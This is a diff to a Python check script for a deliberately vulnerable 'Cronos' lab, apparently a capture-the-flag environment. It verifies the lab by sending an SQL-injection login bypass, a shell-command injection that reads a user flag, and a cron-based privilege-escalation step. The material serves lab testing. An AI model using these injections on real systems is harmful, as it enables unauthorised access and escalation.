@@ -39,23 +39,30 @@ demand(www.status_code==200 and "Cronos" in www.text,"www.cronos.test does not s
 
 http=requests.Session()
 http.headers.update({"Host":"admin.cronos.test"})
-admin=http.get(BASE+"/index.php",timeout=12)
-demand(admin.status_code==200 and "Username" in admin.text,"Admin VHost unavailable")
+admin=http.get(BASE+"/",timeout=12)
+demand(admin.status_code==200 and all(x in admin.text for x in ("Login","UserName :","Password :","Submit","Advertisement","offline lab")),
+       "Admin login page or original Advertisement slot is missing")
+css=http.get(BASE+"/style.css",timeout=12)
+demand(css.status_code==200 and ".ad-panel" in css.text,"Admin stylesheet is not served")
 unauth=http.get(BASE+"/welcome.php",allow_redirects=False,timeout=12)
 demand(unauth.status_code in (301,302,303) and "index.php" in unauth.headers.get("Location",""),"Auth boundary missing")
 bad=http.post(BASE+"/index.php",data={"username":"admin","password":"wrong"},timeout=12)
 demand("invalid" in bad.text.lower(),"Wrong password should fail")
 p=http.post(BASE+"/index.php",data={"username":"' or 1=1-- -","password":"x"},timeout=12)
-demand(p.status_code==200 and "Net Tool" in p.text,"Native mysqli SQL injection bypass failed")
+demand(p.status_code==200 and "Net Tool v0.1" in p.text,"Native mysqli SQL injection bypass failed")
 demand(FLAGS["sql"] in p.text,"DB-backed authenticated notice Flag missing")
-print("PASS 02: PHP mysqli SQL injection, real session auth and seeded DB Flag",flush=True)
+demand(all(x in p.text for x in ('name="command"','value="traceroute"','value="ping -c 1"','name="host"','value="8.8.8.8"','value="Execute!"','Sign Out')),
+       "Net Tool form controls or Sign Out link are incomplete")
+print("PASS 02: admin login, Advertisement slot, real session and DB-backed notice Flag",flush=True)
 
 normal=http.post(BASE+"/welcome.php",data={"command":"ping -c 1","host":"127.0.0.1"},timeout=12)
 demand(normal.status_code==200 and ("bytes from" in normal.text.lower() or "min/avg" in normal.text.lower()),"Real ping unavailable")
+trace=http.post(BASE+"/welcome.php",data={"command":"traceroute","host":"127.0.0.1"},timeout=18)
+demand(trace.status_code==200 and "127.0.0.1" in trace.text,"Real traceroute unavailable")
 cmd=http.post(BASE+"/welcome.php",data={"command":"ping -c 1","host":"127.0.0.1; id; cat /home/noulis/user.txt"},timeout=12)
 demand(cmd.status_code==200 and "uid=33(www-data)" in cmd.text and FLAGS["user"] in cmd.text,
        f"Actual www-data command injection or User Flag missing: HTTP {cmd.status_code}, UID visible={'uid=33(www-data)' in cmd.text}, expected flag visible={FLAGS['user'] in cmd.text}")
-print("PASS 03: system ping and PHP exec argument injection; www-data gets User Flag",flush=True)
+print("PASS 03: normal ping/traceroute and PHP exec argument injection; www-data gets User Flag",flush=True)
 
 # Emulate malicious editing of the real Laravel artisan PHP file through www-data.
 # Keep the genuine Laravel application and append a short root-only proof action
@@ -66,10 +73,18 @@ before=http.post(BASE+"/welcome.php",data={"command":"ping -c 1","host":"127.0.0
 demand(FLAGS["root"] not in before.text,"Root Flag readable by www-data before cron execution")
 attack=http.post(BASE+"/welcome.php",data={"command":"ping -c 1","host":payload},timeout=14)
 demand(attack.status_code==200,"Cannot reach command injection to alter writable artisan")
+root_found=False
 for t in range(100):
     probe=http.post(BASE+"/welcome.php",data={"command":"ping -c 1","host":"127.0.0.1; cat /tmp/cronos-root-proof 2>/dev/null"},timeout=14)
     if FLAGS["root"] in probe.text:
+        root_found=True
         print("PASS 04: real root cron executed www-data-owned Laravel artisan and wrote exact Root Flag",flush=True)
-        sys.exit(0)
+        break
     time.sleep(1)
-raise AssertionError("Root cron execution not observed within 100 seconds")
+demand(root_found,"Root cron execution not observed within 100 seconds")
+
+logout=http.get(BASE+"/logout.php",allow_redirects=False,timeout=12)
+demand(logout.status_code in (301,302,303) and "index.php" in logout.headers.get("Location",""),"Sign Out link did not return to the login page")
+after_logout=http.get(BASE+"/welcome.php",allow_redirects=False,timeout=12)
+demand(after_logout.status_code in (301,302,303) and "index.php" in after_logout.headers.get("Location",""),"Session remained active after Sign Out")
+print("PASS 05: Sign Out invalidates the session and returns to login",flush=True)
